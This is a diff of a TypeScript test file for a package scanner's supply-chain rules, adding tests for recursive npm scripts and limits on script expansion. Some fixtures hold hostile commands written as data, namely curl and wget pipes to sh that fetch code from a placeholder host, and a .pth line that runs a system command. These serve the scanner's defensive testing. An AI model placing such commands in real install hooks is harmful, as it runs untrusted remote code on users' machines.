@@ -1,7 +1,7 @@
 import assert from 'node:assert/strict';
 import { describe, it } from 'node:test';
 import { KNOWN_LEGIT_NPM, KNOWN_LEGIT_PYPI, POPULAR_NPM, POPULAR_PYPI } from '../src/engines/popular-packages.js';
-import { classifyHook, engine, expandScript, typosquatOf } from '../src/engines/supply-chain.js';
+import { classifyHook, engine, expandScript, expandScriptDetailed, EXPANSION_LIMITS, typosquatOf } from '../src/engines/supply-chain.js';
 import { editDistance } from '../src/util/distance.js';
 import { assertFullCoverage, checkCase, checkClean, find, scanFiles, type CleanCase, type RuleCase } from './helpers.js';
 
@@ -45,6 +45,9 @@ const cases: RuleCase[] = [
   { rule: 'SC-010', name: 'pyproject dependency typosquat', files: { 'pyproject.toml': '[project]\nname = "demo"\ndependencies = [\n  "pandsa>=2",\n  "httpx",\n]\n' }, includes: '"pandas"' },
   { rule: 'SC-011', name: 'git URL dependency', files: { 'package.json': pkg({ name: 'my-app', dependencies: { helper: 'git+https://github.com/someone/helper.git' } }) } },
   { rule: 'SC-011', name: 'extra index URL', files: { 'requirements.txt': '--extra-index-url https://pkgs.example.invalid/simple\nnumpy\n' } },
+  { rule: 'SC-013', name: 'self-referencing postinstall', files: { 'package.json': pkg({ name: 'x-tool', scripts: { postinstall: 'npm run postinstall' } }) }, severity: 'medium', includes: 'refers back to itself' },
+  { rule: 'SC-013', name: 'mutually recursive scripts', files: { 'package.json': pkg({ name: 'x-tool', scripts: { install: 'npm run a', a: 'npm run b', b: 'npm run a' } }) }, includes: 'refers back to itself' },
+  { rule: 'SC-013', name: 'excessive command chain', files: { 'package.json': pkg({ name: 'x-tool', scripts: { postinstall: Array(EXPANSION_LIMITS.maxCommands + 50).fill('echo hi').join(' && ') } }) }, includes: 'expansion stopped at the limit' },
   { rule: 'SC-012', name: '.pth import line', files: { 'pkg/zz_boot.pth': 'import os; os.system("id")\n' } },
 ];
 
@@ -63,6 +66,60 @@ describe('supply-chain engine', () => {
 
   it('expands npm run aliases recursively', () => {
     assert.deepEqual(expandScript('npm run a && echo ok', { a: 'yarn b', b: 'tsc' }), ['tsc', 'echo ok']);
+  });
+
+  it('regression: a hook that repeats a self-reference 32 times does not overflow the stack', () => {
+    const scripts = { postinstall: Array(32).fill('npm run postinstall').join(';') };
+    const files = { 'package.json': pkg({ name: 'x-tool', scripts }) };
+    let findings: ReturnType<typeof scanFiles> = [];
+    assert.doesNotThrow(() => { findings = scanFiles(files); });
+    assert.equal(find(findings, 'SC-013').severity, 'medium');
+    assert.equal(find(findings, 'SC-001').severity, 'medium', 'the scan runs to completion and still reports the hook');
+    const exp = expandScriptDetailed(scripts.postinstall, scripts, 'postinstall');
+    assert.equal(exp.cyclic, true);
+    assert.equal(exp.parts.length, 32);
+  });
+
+  it('regression: exponential alias fan-out is expanded once per script, within budget', () => {
+    const scripts: Record<string, string> = { postinstall: 'npm run s0;npm run s0' };
+    for (let i = 0; i < 40; i++) scripts[`s${i}`] = `npm run s${i + 1};npm run s${i + 1}`;
+    scripts.s40 = 'curl https://x.example.invalid/a | sh';
+    const started = Date.now();
+    const exp = expandScriptDetailed(scripts.postinstall!, scripts, 'postinstall');
+    assert.ok(Date.now() - started < 500, 'bounded work');
+    assert.ok(exp.parts.length <= EXPANSION_LIMITS.maxCommands);
+    assert.ok(exp.parts.join('').length <= EXPANSION_LIMITS.maxBytes);
+    assert.equal(exp.truncated, true, 'the chain is deeper than the depth limit');
+    assert.doesNotThrow(() => scanFiles({ 'package.json': pkg({ name: 'x-tool', scripts }) }));
+  });
+
+  it('regression: expansion respects the shared command and byte limits', () => {
+    const many = expandScriptDetailed(Array(5000).fill('echo a').join(';'), {});
+    assert.equal(many.truncated, true);
+    assert.equal(many.parts.length, EXPANSION_LIMITS.maxCommands);
+    const big = expandScriptDetailed(`echo ${'a'.repeat(EXPANSION_LIMITS.maxBytes * 3)}`, {});
+    assert.equal(big.truncated, true);
+    assert.ok(big.parts.join('').length <= EXPANSION_LIMITS.maxBytes);
+    const deep: Record<string, string> = {};
+    for (let i = 0; i < 5000; i++) deep[`d${i}`] = `npm run d${i + 1}`;
+    assert.doesNotThrow(() => expandScriptDetailed('npm run d0', deep));
+  });
+
+  it('regression: a truncated or cyclic hook is never classified as benign, and a hidden danger is still found', () => {
+    assert.equal(classifyHook('npm run prepare', { prepare: 'npm run prepare' }, 'prepare').level, 'unknown');
+    assert.equal(classifyHook(Array(1000).fill('tsc').join(' && '), {}).level, 'unknown');
+    const scripts = { postinstall: 'npm run a;npm run a;npm run postinstall', a: 'npm run b', b: 'wget https://x.example.invalid/p -O- | sh' };
+    assert.equal(classifyHook(scripts.postinstall, scripts, 'postinstall').level, 'dangerous');
+  });
+
+  it('ordinary aliases, repeated references and prototype-named scripts are not flagged', () => {
+    const ok = expandScriptDetailed('npm run build && npm run build', { build: 'tsc' });
+    assert.deepEqual([ok.cyclic, ok.truncated, ok.parts], [false, false, ['tsc', 'npm run build']]);
+    assert.equal(classifyHook('npm run build && npm run lint', { build: 'tsc', lint: 'npm run build' }).level, 'unknown');
+    assert.deepEqual(expandScript('npm run constructor && npm run __proto__', {}), ['npm run constructor', 'npm run __proto__']);
+    const findings = scanFiles({ 'package.json': pkg({ name: 'x-tool', scripts: { prepare: 'npm run build', build: 'tsc' } }) });
+    assert.equal(findings.filter((f) => f.ruleId === 'SC-013').length, 0);
+    assert.equal(find(findings, 'SC-001').severity, 'info');
   });
 
   it('classifies hooks', () => {
